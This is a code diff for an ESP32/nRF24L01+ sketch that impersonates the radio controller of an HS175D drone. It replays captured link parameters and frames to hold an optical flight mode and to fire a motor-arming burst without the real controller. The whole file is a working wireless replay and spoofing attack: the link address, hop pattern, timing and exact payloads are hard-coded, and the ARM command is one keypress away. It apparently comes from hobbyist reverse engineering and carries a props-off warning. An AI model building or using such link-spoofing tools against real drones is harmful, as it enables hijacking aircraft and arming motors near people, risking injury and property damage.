@@ -1,106 +1,103 @@
 /*
-  esp32_nrf24_optical_tx  —  RC243 link impersonator (GPS <-> OPTICAL mode switch)
-  ================================================================================
-  Sends the exact air-frame the RC243 controller transmits to flip the HS175D
-  flight mode, using the BK2425 link parameters captured off the MM32<->BK2425
-  SPI bus on 2026-07-01 (see dumps/rc_boot_config_2026-07-01.txt).
+  esp32_nrf24_optical_tx  —  RC243 / HS175D link IMPERSONATOR (replay)
+  ====================================================================
+  Full RC-free replay: streams the neutral heartbeat, holds OPTICAL, and fires
+  the discrete ARM (motor-idle) command — all captured byte-for-byte off the real
+  link and confirmed over the air (esp32_nrf24_rc_listen, 2026-07-03).
 
-  Hardware: ESP32 (NodeMCU-32S) + nRF24L01+  (SAME wiring as the sniffer)
-            CE = GPIO4, CSN = GPIO5, SPI = VSPI (SCK18/MISO19/MOSI23), 3V3 + cap.
+  Hardware: ESP32 (NodeMCU-32S) + nRF24L01+  (CE=GPIO4, CSN=GPIO5, VSPI, 3V3 + cap).
 
-  Captured link key (do NOT change unless a re-capture says so):
-     TX_ADDR  = AB AC AD AE AF   (5-byte, written LSB-first: AB is byte0)
-     AddrWidth= 5                 (SETUP_AW=0x03)
-     DataRate = 1 Mbps            (RF_SETUP=0x04)
-     CRC      = 16-bit / 2-byte   (CONFIG=0x4E -> EN_CRC=1, CRCO=1)
-     AutoAck  = OFF               (EN_AA=0x00)
-     Retries  = 0                 (SETUP_RETR=0x00)
-     Hop set  = ch 25/41/57/73    (0x19/0x29/0x39/0x49); boot ch 9 (0x09)
-     Payload  = 10 bytes
+  LINK (CONFIRMED over the air):
+     ADDRESS  = 2F 6D 23 58 A1   (RF24-lib order; = on-air A1 58 23 6D 2F reversed)
+     Hop set  = ch 0x19/0x29/0x39/0x49, 2 packets per channel, ~4.4 ms apart
+     DataRate = 1 Mbps,  CRC = 16-bit,  AutoAck = OFF,  addr width 5,  payload 10
 
-  Air payloads (10 bytes, exactly as seen after A0=W_TX_PAYLOAD):
-     GPS/idle : 7E 00 00 00 00 20 00 00 00 B3
-     OPTICAL  : 7E 00 00 00 00 20 40 00 00 73   (byte6=0x40 = optical flag)
-  The mode bit is MOMENTARY on the real RC (~17 frames at the toggle edge), so we
-  send a short burst across every hop channel rather than holding it forever.
+  FRAMES (exact captures; byte0 is a heartbeat toggle 7E<->7F, checksum tracks it):
+     NEUTRAL  : 7E 00 00 00 00 20 00 00 00 B3  /  7F .. 00 .. B4
+     OPTICAL  : 7E 00 00 00 00 20 40 00 00 73  /  7F .. 40 .. 74   (byte6=0x40 HELD)
+     ARM burst: 9D 00 00 00 00 20 00 00 00 12       (precursor, once)
+                FF 00 00 00 00 20 00 00 01 33       (flag frame)
+                53 10 02 03 04 05 06 07 08 9F       (motor-idle / arm opcode)
 
   Serial (115200):
-     o = burst OPTICAL frame  (GPS -> optical)
-     g = burst GPS frame      (optical -> GPS)
-     h = toggle continuous HOLD of the current frame (for experimentation)
-     n = neutral/idle = same as g
-     ? = print radio details
+     n / g = stream NEUTRAL (idle, byte6=00)
+     o     = stream OPTICAL (byte6=40 held)
+     a     = fire the ARM burst once (then resume current neutral/optical stream)
+     s     = pause / resume streaming
+     ?     = radio details
 
-  CAVEATS (read dumps/rc_boot_config_2026-07-01.txt):
-   - TX_ADDR was a single clean free-run read; re-confirm before trusting an implant.
-   - Arm authority is still RC-only. Best first bench test = RC ON + armed, then press
-     'o' and watch the drone flip (co-transmit). Then try RC OFF.
-   - If nothing happens, the likeliest single wrong bit is address byte-order — flip
-     REVERSE_ADDR to 1 and re-try.
+  ⚠ SAFETY: this arms a real drone. PROPS OFF, drone secured, before pressing 'a'.
 */
 
 #include <SPI.h>
 #include "RF24.h"
 #include "printf.h"
 
-// ---- radio object: match the sniffer (CE=4, CSN=5) ----
-#if defined(__AVR_ATmega2560__)
-  RF24 radio(49, 53);
-#elif defined(__AVR_ATmega328P__)
-  RF24 radio(9, 10);
-#else                       // ESP32 (NodeMCU-32S) + everything else
-  RF24 radio(4, 5);         // CE = GPIO4, CSN = GPIO5
-#endif
+RF24 radio(4, 5);                 // CE=GPIO4, CSN=GPIO5
 
-// ---- captured link parameters ----
-#define REVERSE_ADDR 0      // set 1 if no response — flips address byte order
-static const uint8_t TX_ADDR_LSBFIRST[5] = { 0xAB, 0xAC, 0xAD, 0xAE, 0xAF };
+// CONFIRMED over the air 2026-07-03 (RXed live RC packets on reversed pipe).
+static const uint8_t LINK_ADDR[5] = { 0x2F, 0x6D, 0x23, 0x58, 0xA1 };
 
-// Hop pattern EXACTLY as captured (gps_base.sr): fixed rotation 19->29->39->49,
-// 2 packets per channel, ~4.4 ms packet period (~227 pkt/s). We emulate the RC's
-// rhythm rather than spraying blind, so our packets land in the drone's RX window.
-static const uint8_t HOP[] = { 25, 41, 57, 73 };   // 0x19,0x29,0x39,0x49 (ascending)
-static const uint8_t N_HOP = sizeof(HOP) / sizeof(HOP[0]);
-static const uint8_t  PKTS_PER_CH   = 2;           // captured: 2 packets, then hop
-static const uint16_t PKT_PERIOD_US = 4400;        // captured: ~4.4 ms between packets
+static const uint8_t HOP[]        = { 0x19, 0x29, 0x39, 0x49 };
+static const uint8_t N_HOP        = sizeof(HOP);
+static const uint8_t  PKTS_PER_CH = 2;
+static const uint16_t PKT_US      = 4400;
 
-// exact 10-byte air payloads
-static const uint8_t FRAME_GPS[10]     = { 0x7E,0x00,0x00,0x00,0x00,0x20,0x00,0x00,0x00,0xB3 };
-static const uint8_t FRAME_OPTICAL[10] = { 0x7E,0x00,0x00,0x00,0x00,0x20,0x40,0x00,0x00,0x73 };
+// exact 10-byte frames (index [0]=heartbeat 7E, [1]=heartbeat 7F)
+static const uint8_t NEUTRAL[2][10] = {
+  { 0x7E,0x00,0x00,0x00,0x00,0x20,0x00,0x00,0x00,0xB3 },
+  { 0x7F,0x00,0x00,0x00,0x00,0x20,0x00,0x00,0x00,0xB4 },
+};
+static const uint8_t OPTICAL[2][10] = {
+  { 0x7E,0x00,0x00,0x00,0x00,0x20,0x40,0x00,0x00,0x73 },
+  { 0x7F,0x00,0x00,0x00,0x00,0x20,0x40,0x00,0x00,0x74 },
+};
+static const uint8_t ARM_PRE[10] = { 0x9D,0x00,0x00,0x00,0x00,0x20,0x00,0x00,0x00,0x12 };
+static const uint8_t ARM_FLAG[10]= { 0xFF,0x00,0x00,0x00,0x00,0x20,0x00,0x00,0x01,0x33 };
+static const uint8_t ARM_CMD[10] = { 0x53,0x10,0x02,0x03,0x04,0x05,0x06,0x07,0x08,0x9F };
 
-// live frame streamed continuously (we ARE the RC); flip with o/g at runtime
-const uint8_t* liveFrame = FRAME_GPS;
-bool streaming = true;                              // stream on boot
-
-void applyAddr() {
-  uint8_t a[5];
-  for (int i = 0; i < 5; i++)
-    a[i] = REVERSE_ADDR ? TX_ADDR_LSBFIRST[4 - i] : TX_ADDR_LSBFIRST[i];
-  radio.openWritingPipe(a);
-}
+bool opticalMode = false;         // false=neutral, true=optical (byte6=40)
+bool streaming   = true;
+uint8_t hb       = 0;             // heartbeat toggle 0/1
 
 void configureRadio() {
   radio.setAddressWidth(5);
   radio.setDataRate(RF24_1MBPS);
-  radio.setCRCLength(RF24_CRC_16);     // 2-byte CRC (CONFIG CRCO=1)
-  radio.setAutoAck(false);             // EN_AA = 0
-  radio.setRetries(0, 0);              // SETUP_RETR = 0
-  radio.setPayloadSize(10);            // static 10-byte payload
-  radio.setPALevel(RF24_PA_HIGH);      // RF_SETUP power ~ mid/high
+  radio.setCRCLength(RF24_CRC_16);
+  radio.setAutoAck(false);
+  radio.setRetries(0, 0);
+  radio.setPayloadSize(10);
+  radio.setPALevel(RF24_PA_HIGH);
   radio.disableDynamicPayloads();
-  applyAddr();
-  radio.stopListening();               // TX mode
+  radio.openWritingPipe(LINK_ADDR);
+  radio.stopListening();
 }
 
-// Emulate ONE full RC hop cycle: each channel in order, PKTS_PER_CH packets,
-// paced at the captured packet period. Reads liveFrame each packet so an o/g
-// press flips GPS<->optical mid-stream exactly like pressing the RC mode button.
+// send one 10-byte frame on the current hop channel, advance heartbeat
+void tx(const uint8_t* f) { radio.write(f, 10); }
+
+// Emulate one RC hop cycle streaming the current mode's frame.
 void streamHopCycle() {
   for (uint8_t h = 0; h < N_HOP; h++) {
     radio.setChannel(HOP[h]);
     for (uint8_t p = 0; p < PKTS_PER_CH; p++) {
-      radio.write(liveFrame, 10);      // autoAck off -> fire and forget
-      delayMicroseconds(PKT_PERIOD_US);
+      const uint8_t* f = opticalMode ? OPTICAL[hb] : NEUTRAL[hb];
+      tx(f);
+      hb ^= 1;
+      delayMicroseconds(PKT_US);
+    }
+  }
+}
+
+// Fire the discrete ARM burst across the hop set (precursor once, then flag/cmd pairs).
+void fireArmBurst() {
+  Serial.println("ARM burst -> drone (PROPS OFF!)");
+  for (uint8_t h = 0; h < N_HOP; h++) { radio.setChannel(HOP[h]); tx(ARM_PRE); delayMicroseconds(PKT_US); }
+  for (uint8_t rep = 0; rep < 6; rep++) {
+    for (uint8_t h = 0; h < N_HOP; h++) {
+      radio.setChannel(HOP[h]);
+      tx(ARM_FLAG); delayMicroseconds(PKT_US);
+      tx(ARM_CMD);  delayMicroseconds(PKT_US);
     }
   }
 }
@@ -109,33 +106,24 @@ void setup() {
   Serial.begin(115200);
   while (!Serial) {}
   printf_begin();
-
-  if (!radio.begin()) {
-    Serial.println("radio NOT responding - check 3.3V, cap, common GND, wiring");
-    while (1) {}
-  }
+  if (!radio.begin()) { Serial.println("radio NOT responding - check 3V3/cap/GND/wiring"); while (1) {} }
   configureRadio();
   radio.printDetails();
-  Serial.println();
-  Serial.println("RC243 emulator ready - streaming GPS frames at captured cadence.");
-  Serial.println("  o = switch to OPTICAL   g/n = switch to GPS");
-  Serial.println("  s = pause/resume stream   ? = details");
+  Serial.println("\nHS175D impersonator (addr 2F 6D 23 58 A1). Streaming NEUTRAL.");
+  Serial.println("  n/g=neutral   o=optical(hold)   a=ARM burst   s=pause   ?=details");
+  Serial.println("  >>> PROPS OFF before 'a' <<<");
 }
 
 void loop() {
-  // Continuously emulate the RC's hop cycle so the drone stays phase-tracked to US.
   if (streaming) streamHopCycle();
 
   if (Serial.available()) {
-    char c = Serial.read();
-    switch (c) {
-      case 'o': liveFrame = FRAME_OPTICAL; Serial.println("-> OPTICAL"); break;
+    switch (Serial.read()) {
+      case 'o': opticalMode = true;  Serial.println("-> OPTICAL (byte6=40 held)"); break;
       case 'g':
-      case 'n': liveFrame = FRAME_GPS;     Serial.println("-> GPS");     break;
-      case 's':
-        streaming = !streaming;
-        Serial.print("stream "); Serial.println(streaming ? "ON" : "OFF");
-        break;
+      case 'n': opticalMode = false; Serial.println("-> NEUTRAL"); break;
+      case 'a': fireArmBurst(); break;
+      case 's': streaming = !streaming; Serial.print("stream "); Serial.println(streaming?"ON":"OFF"); break;
       case '?': radio.printDetails(); break;
       default: break;
     }
